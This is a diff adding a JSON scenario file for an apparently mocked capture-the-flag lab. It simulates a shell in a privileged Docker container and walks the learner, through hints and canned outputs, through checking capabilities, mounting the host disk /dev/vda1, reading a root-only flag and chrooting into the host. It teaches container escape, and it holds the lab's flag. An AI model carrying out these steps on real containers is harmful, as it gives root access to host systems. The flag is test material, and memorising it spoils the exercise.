@@ -1,0 +1,115 @@
+{
+  "hostname": "monitor",
+  "prompt": "root@monitor:/# ",
+  "boot": [
+    "[lab] pulling image csl/privileged-monitor:1.0 ... done",
+    "[lab] docker run --privileged -it csl/privileged-monitor:1.0",
+    "[lab] container monitor started (mock mode)"
+  ],
+  "hints": [
+    "What powers does this process have? The kernel lists them in /proc/self/status (look at CapEff).",
+    "A privileged container can see the host's devices. Which disks are attached? Try `ls /dev` or `lsblk`.",
+    "A disk you can see, you can mount, for example onto /mnt.",
+    "On a mounted host disk, root's home folder is /root. What's in there?",
+    "Exact commands: `mount /dev/vda1 /mnt` then `cat /mnt/root/flag.txt`"
+  ],
+  "commands": [
+    {
+      "cmd": [
+        "id",
+        "whoami"
+      ],
+      "out": "uid=0(root) gid=0(root) groups=0(root)"
+    },
+    {
+      "cmd": [
+        "hostname"
+      ],
+      "out": "monitor"
+    },
+    {
+      "cmd": [
+        "grep CapEff /proc/self/status",
+        "cat /proc/self/status | grep CapEff",
+        "grep Cap /proc/self/status"
+      ],
+      "out": "CapEff:\t000001ffffffffff\n\nEvery bit is set: this process has all 41 capabilities (Linux 5.9 and later). You get this from --privileged or --cap-add ALL; --privileged also exposes the host's devices."
+    },
+    {
+      "cmd": [
+        "capsh --decode=000001ffffffffff"
+      ],
+      "out": "0x000001ffffffffff=cap_chown,cap_dac_override,cap_dac_read_search,cap_fowner,cap_fsetid,cap_kill,cap_setgid,cap_setuid,cap_setpcap,cap_linux_immutable,cap_net_bind_service,cap_net_broadcast,cap_net_admin,cap_net_raw,cap_ipc_lock,cap_ipc_owner,cap_sys_module,cap_sys_rawio,cap_sys_chroot,cap_sys_ptrace,cap_sys_pacct,cap_sys_admin,cap_sys_boot,cap_sys_nice,cap_sys_resource,cap_sys_time,cap_sys_tty_config,cap_mknod,cap_lease,cap_audit_write,cap_audit_control,cap_setfcap,cap_mac_override,cap_mac_admin,cap_syslog,cap_wake_alarm,cap_block_suspend,cap_audit_read,cap_perfmon,cap_bpf,cap_checkpoint_restore"
+    },
+    {
+      "cmd": [
+        "ls /dev"
+      ],
+      "out": "autofs  console  fd    kmsg   mem   null  ptmx  random  shm     stdin   tty   tty0  urandom  vda   vda1  vda15  zero\nbsg     cpu     full  loop0  mqueue  port  pts   rtc0    stderr  stdout  tty1  ttyS0  vcs   vdb   vhost-net\n\nvda, vda1 and vdb are the host's disks. A normal container would not see them."
+    },
+    {
+      "cmd": [
+        "lsblk",
+        "fdisk -l"
+      ],
+      "out": "NAME    MAJ:MIN RM  SIZE RO TYPE MOUNTPOINTS\nvda     254:0    0   60G  0 disk\n├─vda1  254:1    0 59.9G  0 part\n└─vda15 254:15   0  106M  0 part\nvdb     254:16   0  364K  1 disk"
+    },
+    {
+      "cmd": [
+        "mount | grep ' / '",
+        "mount"
+      ],
+      "out": "overlay on / type overlay (rw,relatime,lowerdir=/var/lib/docker/overlay2/l/...,upperdir=...,workdir=...)\n\nYour root (/) is the container's overlay filesystem, not the host disk."
+    },
+    {
+      "cmd": [
+        "mkdir -p /mnt/host",
+        "mkdir /mnt/host"
+      ],
+      "out": ""
+    },
+    {
+      "cmd": [
+        "mount /dev/vda1 /mnt",
+        "mount /dev/vda1 /mnt/host"
+      ],
+      "out": ""
+    },
+    {
+      "cmd": [
+        "ls /mnt",
+        "ls /mnt/host"
+      ],
+      "out": "bin   dev  home  lib64       media  opt   root  sbin  sys  usr\nboot  etc  lib   lost+found  mnt    proc  run   srv   tmp  var\n\nThat is the host's root filesystem."
+    },
+    {
+      "cmd": [
+        "ls /mnt/root",
+        "ls /mnt/host/root",
+        "ls -la /mnt/root"
+      ],
+      "out": "flag.txt"
+    },
+    {
+      "cmd": [
+        "cat /mnt/root/flag.txt",
+        "cat /mnt/host/root/flag.txt"
+      ],
+      "out": "CSL{privileged-means-host-root}\n\nYou read a root-only file on the HOST from inside a container. Submit the flag on the right."
+    },
+    {
+      "cmd": [
+        "cat /mnt/etc/hostname",
+        "cat /mnt/host/etc/hostname"
+      ],
+      "out": "lab-host-01"
+    },
+    {
+      "cmd": [
+        "chroot /mnt /bin/sh -c hostname",
+        "chroot /mnt hostname"
+      ],
+      "out": "lab-host-01\n\nchroot into the host disk: from here an attacker could add an SSH key or a cron job on the host."
+    }
+  ]
+}
